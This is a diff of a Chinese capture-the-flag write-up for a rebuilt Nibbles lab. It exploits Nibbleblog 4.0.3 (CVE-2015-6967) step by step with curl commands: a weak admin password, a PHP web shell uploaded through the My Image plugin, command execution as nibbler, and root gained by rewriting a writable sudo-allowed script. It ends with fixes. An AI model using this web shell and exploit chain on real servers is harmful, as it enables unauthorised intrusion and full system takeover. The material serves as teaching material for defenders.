@@ -2,75 +2,236 @@
 
 ## 目标
 
-识别真实 Nibbleblog 4.0.3 CMS，利用 My Image 插件的文件上传缺陷取得 nibbler 用户执行权限，再利用用户可写且被 sudo 允许执行的监控脚本完成 Root 提权。
+从公开博客服务开始，发现 Nibbleblog 4.0.3，利用 My Image 插件的认证后任意文件上传取得 `nibbler` 身份的命令执行，再检查用户目录中的维护归档和 sudo 规则，最终以 root 身份执行可写的维护脚本。
 
-## 1. 侦察公开站点
+本题的两个 Flag 分别位于 `nibbler` 用户目录和 root 目录。以下过程从一个全新靶机实例开始。
 
-先将目标 IP 映射到 `nibbles.trytopwn.test`，再通过该主机名访问站点。这样 CMS 生成的 Atom Feed、Sitemap 和规范链接会保持指向目标，而不是错误地跳转到本机回环地址。
+## 1. 侦察公开服务
 
+先扫描目标主机的 TCP 服务：
 
-先访问首页。页面只显示简单的欢迎内容，不要立即假设它是静态站点。查看 HTML 源码，可以发现指向 `/nibbleblog/` 的注释线索。
-
-访问该目录，检查公开 README、配置文件与用户信息文件。README 显示版本为 Nibbleblog 4.0.3。
-
-## 2. 识别 CMS 管理功能
-
-访问 `/nibbleblog/admin.php`，确认这是原版 Nibbleblog 管理登录页。使用题目提供的默认后台凭据进入控制面板。
-
-在插件管理中找到 My Image 插件，查看其安装与配置页面。该功能需要接收图片文件并将其保存到插件目录。
-
-## 3. 利用插件上传缺陷
-
-检查上游 Nibbleblog 4.0.3 的插件配置控制器。文件上传处理使用 PHP 的 `move_uploaded_file()`，但没有可靠限制上传文件的可执行扩展名。
-
-通过正常的插件配置表单上传 PHP 文件。上传后的文件被放置在 My Image 插件目录中，并由 Apache/PHP 处理。由于 Apache worker 以 nibbler 用户运行，上传文件中的 PHP 代码也以该用户身份执行。
-
-通过执行身份确认当前用户为 nibbler，并读取：
-
-~~~sh
-id
-cat /home/nibbler/user.txt
+~~~bash
+$ nmap -sC -sV -oN nibbles.nmap <TARGET_IP>
 ~~~
 
-## 4. 检查本地文件与 sudo 权限
+当前容器对外提供 SSH 和 HTTP 服务。先从 HTTP 页面开始检查：
 
-在 nibbler 的 home 目录中发现 `personal.zip`。解压后得到监控脚本：
-
-~~~sh
-cd /home/nibbler
-unzip personal.zip
-ls -l personal/stuff/monitor.sh
-sudo -l
+~~~bash
+$ curl -i http://<TARGET_IP>/
 ~~~
 
-监控脚本由 nibbler 所有且可写，而 sudoers 允许 nibbler 以 root 身份执行这个固定路径的脚本。问题在于 sudo 限制了脚本路径，却没有确保脚本内容不可被低权限用户修改。
+首页内容非常简单。查看原始 HTML，可以发现页面中有一条注释：
 
-## 5. 修改监控脚本并提权
-
-将监控脚本内容替换为需要以 root 身份执行的操作，再通过允许的 sudo 命令运行该脚本。验证执行身份为 UID 0 后，读取：
-
-~~~sh
-cat /root/root.txt
+~~~html
+<b>Hello world!</b>
+<!-- /nibbleblog/ -->
 ~~~
 
-提交精确的 Root Flag。
+这条注释指向了一个应用目录。访问该目录并检查公开文件：
 
-## 漏洞链总结
+~~~bash
+$ curl -fsS http://<TARGET_IP>/nibbleblog/README | head -n 8
+====== Nibbleblog ======
+Version: v4.0.3
+Codename: Coffee
+Release date: 2014-04-01
+~~~
 
-1. 首页源码暴露 CMS 子目录。
-2. 识别原版 Nibbleblog 4.0.3。
-3. 登录真实 CMS 管理后台并安装 My Image 插件。
-4. 利用插件上传处理缺陷执行 PHP，取得 nibbler 身份。
-5. 读取 User Flag。
-6. 解压 personal.zip，发现用户可写的监控脚本。
-7. 利用 sudo 对固定脚本路径的错误授权取得 root。
-8. 读取 Root Flag。
+由此确认目标运行的是 Nibbleblog 4.0.3。它不是一个只展示欢迎信息的静态页面，后续需要检查 CMS 的管理功能和公开数据目录。
 
-## 真实组件与复现边界
+当前重建的 CMS 会生成指向 `nibbles.trytopwn.test` 的绝对链接。若使用浏览器访问，发现页面链接跳转到该主机名时，将目标 IP 加入本地 hosts：
 
-- Nibbleblog 4.0.3：固定上游提交 `6fe138276e82ed604bb35a960327a4ac0b485097`。
-- CVE-2015-6967：原版 My Image 插件文件上传缺陷。
-- Apache 与 PHP：实际处理上传文件。
-- sudo：实际执行被授权的监控脚本。
+~~~bash
+$ TARGET_IP='<TARGET_IP>'
+$ printf '%s nibbles.trytopwn.test\n' "$TARGET_IP" | sudo tee -a /etc/hosts
+~~~
 
-原题的首页和 `personal.zip` 内容没有公开。本复现对这两部分进行了明确标注的行为重建；CMS 登录、插件上传与 sudo 提权使用真实组件和真实漏洞行为，不使用模拟接口或伪造提权程序。
+## 2. 枚举 CMS 用户与站点配置
+
+Nibbleblog 将用户和站点配置保存在 XML 文件中。检查公开可访问的用户资料：
+
+~~~bash
+$ curl -fsS http://<TARGET_IP>/nibbleblog/content/private/users.xml | grep -o 'username="[^"]*"'
+username="admin"
+~~~
+
+这确认了后台账户名为 `admin`。用户资料还包含登录失败计数和黑名单相关记录，因此不应通过大量密码尝试来获取凭据。
+
+继续查看站点配置：
+
+~~~bash
+$ curl -fsS http://<TARGET_IP>/nibbleblog/content/private/config.xml | grep -iE 'Nibbles|nibbles'
+~~~
+
+当前重建的站点名称为 `Nibbles`，通知邮箱为 `nibbles@nibbles.local`。这些值并不是明文密码，但与机器名称形成了明显的上下文线索。
+
+在原题中，管理员使用了弱口令 `nibbles`。这是基于站点名称和配置线索进行的一次有依据的人工猜测，不是从 XML 文件中直接读取到的凭据，也不应通过暴力破解来获得。
+
+## 3. 登录管理后台
+
+管理入口为 `/nibbleblog/admin.php`。使用已确认的用户名和上下文线索进行登录：
+
+~~~bash
+$ curl -i -c cookies.txt -b cookies.txt \
+  --data-urlencode 'username=admin' \
+  --data-urlencode 'password=nibbles' \
+  'http://<TARGET_IP>/nibbleblog/admin.php?controller=user&action=login'
+~~~
+
+使用同一会话访问控制面板：
+
+~~~bash
+$ curl -i -b cookies.txt \
+  'http://<TARGET_IP>/nibbleblog/admin.php?controller=dashboard&action=view'
+~~~
+
+成功登录后，可以访问后台的 Plugins 管理页面。检查 `My Image` 插件的配置功能。该插件用于维护博客首页图片，配置表单包含一个名为 `image` 的文件上传字段。
+
+## 4. 利用 My Image 文件上传取得命令执行
+
+Nibbleblog 4.0.3 的 My Image 插件存在 CVE-2015-6967。问题不在于上传控件是否显示为图片字段，而在于服务端如何处理实际收到的文件。
+
+上游 `admin/controllers/plugins/config.bit` 的处理逻辑会根据上传文件名取得扩展名，并把文件保存为：
+
+~~~php
+$extension = strtolower(pathinfo($file['name'], PATHINFO_EXTENSION));
+$destination = PATH_PLUGINS_DB.$plugin->get_dir_name();
+$complete = $destination.'/'.$field_name.'.'.$extension;
+
+if (move_uploaded_file($file["tmp_name"], $complete))
+{
+    // ...
+}
+~~~
+
+这里的 `$field_name` 来自表单字段。My Image 插件的上传字段名是 `image`，因此上传名为 `proof.php` 的文件后，服务端会将它保存为插件目录中的 `image.php`。
+
+服务端没有把上传内容限制为安全的图片格式，也没有阻止 PHP 扩展名。由于该目录位于 Web 可访问的应用目录中，上传后的 PHP 文件可以被 Apache/PHP 执行。
+
+先创建一个仅用于验证身份的 PHP 命令入口：
+
+~~~bash
+$ cat > shell.php <<'PHP'
+<?php
+if (isset($_GET['cmd'])) {
+    passthru($_GET['cmd']);
+}
+PHP
+~~~
+
+通过已认证的插件配置处理器上传文件：
+
+~~~bash
+$ curl -i -b cookies.txt \
+  -F 'plugin=my_image' \
+  -F 'image=@shell.php;filename=proof.php;type=application/octet-stream' \
+  'http://<TARGET_IP>/nibbleblog/admin.php?controller=plugins&action=config&plugin=my_image'
+~~~
+
+这个请求只提交 `plugin` 和 `image` 两个字段，刻意不提交表单中的 `image_resize` 隐藏字段。上游控制器只有在收到该字段时才会调用图片缩放逻辑；这里不需要让 PHP 文件经过图片处理。
+
+访问上传处理器保存的文件，确认命令执行身份：
+
+~~~bash
+$ curl --get --data-urlencode 'cmd=id -un; id -u' \
+  'http://<TARGET_IP>/nibbleblog/content/private/plugins/my_image/image.php'
+nibbler
+1001
+~~~
+
+命令以 `nibbler` 用户身份运行。这里的身份来自当前 Docker 镜像的 Apache/PHP 运行账户，而不是 Nibbleblog 后台的 `admin` 账户。
+
+读取 User Flag：
+
+~~~bash
+$ curl --get --data-urlencode 'cmd=cat /home/nibbler/user.txt' \
+  'http://<TARGET_IP>/nibbleblog/content/private/plugins/my_image/image.php'
+~~~
+
+返回内容就是本题需要提交的 User Flag。
+
+## 5. 检查用户目录与维护归档
+
+取得 `nibbler` 命令执行后，先检查用户目录：
+
+~~~bash
+$ curl --get --data-urlencode 'cmd=ls -la /home/nibbler' \
+  'http://<TARGET_IP>/nibbleblog/content/private/plugins/my_image/image.php'
+~~~
+
+目录中有一个 `personal.zip`。它包含维护脚本，但在全新实例中，归档中的目录尚未展开。
+
+解压归档并查看脚本：
+
+~~~bash
+$ curl --get --data-urlencode \
+  'cmd=cd /home/nibbler && unzip -oq personal.zip && ls -l personal/stuff/monitor.sh' \
+  'http://<TARGET_IP>/nibbleblog/content/private/plugins/my_image/image.php'
+~~~
+
+脚本位于 `personal/stuff/monitor.sh`，归档由 `nibbler` 所有，解压后的脚本也由该用户拥有。文件所有者具有写权限，因此 `nibbler` 可以修改脚本内容。
+
+## 6. 检查 sudo 规则
+
+查看当前用户允许执行的管理命令：
+
+~~~bash
+$ curl --get --data-urlencode 'cmd=sudo -n -l' \
+  'http://<TARGET_IP>/nibbleblog/content/private/plugins/my_image/image.php'
+~~~
+
+关键授权项是：
+
+~~~text
+(root) NOPASSWD: /home/nibbler/personal/stuff/monitor.sh
+~~~
+
+sudoers 限制了允许执行的脚本路径，却没有保护脚本本身的完整性。被授权执行的文件仍由低权限用户 `nibbler` 所有并可写。
+
+这意味着问题并不在于 sudo 允许执行任意命令，而在于 sudo 以 root 身份执行了一个普通用户可以修改的脚本。
+
+## 7. 修改维护脚本并取得 Root
+
+将维护脚本替换为需要以 root 身份执行的操作。这里将 root 身份证明和 Root Flag 写入临时文件，以便通过现有命令通道读取：
+
+~~~bash
+$ curl --get --data-urlencode \
+  "cmd=printf '%s\n' '#!/bin/sh' '/usr/bin/id > /tmp/nibbles-root-proof' '/bin/cat /root/root.txt > /tmp/nibbles-root-flag' '/bin/chmod 0644 /tmp/nibbles-root-flag' > /home/nibbler/personal/stuff/monitor.sh" \
+  'http://<TARGET_IP>/nibbleblog/content/private/plugins/my_image/image.php'
+~~~
+
+通过原有 sudo 规则执行该脚本：
+
+~~~bash
+$ curl --get --data-urlencode \
+  'cmd=sudo -n /home/nibbler/personal/stuff/monitor.sh && cat /tmp/nibbles-root-proof && cat /tmp/nibbles-root-flag' \
+  'http://<TARGET_IP>/nibbleblog/content/private/plugins/my_image/image.php'
+uid=0(root) gid=0(root) groups=0(root)
+~~~
+
+`id` 输出证明脚本中的命令以 UID 0 运行。最后一行输出为本题需要提交的 Root Flag。
+
+## 漏洞根因与修复
+
+### CVE-2015-6967：认证后任意文件上传
+
+Nibbleblog 的 My Image 插件接收上传文件时，根据用户提供的文件名扩展名构造保存路径，并使用 `move_uploaded_file()` 保存文件。服务端没有可靠限制可执行文件扩展名，也没有把上传文件放在不可执行的 Web 根目录之外。
+
+修复措施包括：升级到已修复版本；在服务端使用扩展名白名单并验证文件内容；为上传文件生成服务端文件名；将上传内容存放在 Web 根目录之外；禁止上传目录执行 PHP。
+
+### sudo 可写脚本导致权限提升
+
+sudoers 对脚本路径的限制不能替代文件权限保护。如果普通用户能够修改 root 将要执行的脚本，那么该用户就能控制 root 执行的命令。
+
+修复时应将脚本及其父目录设为 root 所有，并确保低权限用户不能写入；同时限制脚本可执行的功能和参数，避免把任意命令执行能力交给维护账户。
+
+## 重建边界
+
+当前 Lab 保留真实 Nibbleblog 4.0.3、原生 My Image 上传处理器、PHP 执行路径和 sudo 权限边界。当前容器采用 Alpine 3.15 与 PHP 7.4，而原题运行在 Ubuntu 环境；原题未公开的首页和 `personal.zip` 内容属于有依据的行为重建，不应描述为原始私有文件。
+
+## 参考资料
+
+- Nibbleblog 上游源码：`[admin/controllers/plugins/config.bit](https://github.com/dignajar/nibbleblog/blob/6fe138276e82ed604bb35a960327a4ac0b485097/admin/controllers/plugins/config.bit)`。
+- CVE-2015-6967：`[NVD 漏洞记录](https://nvd.nist.gov/vuln/detail/CVE-2015-6967)`。
+- 0xdf：`[HTB: Nibbles](https://0xdf.gitlab.io/2018/06/30/htb-nibbles.html)`。
+- cornfield：`[HTB: Nibbles](https://cornfield.sh/htb-nibbles/)`。
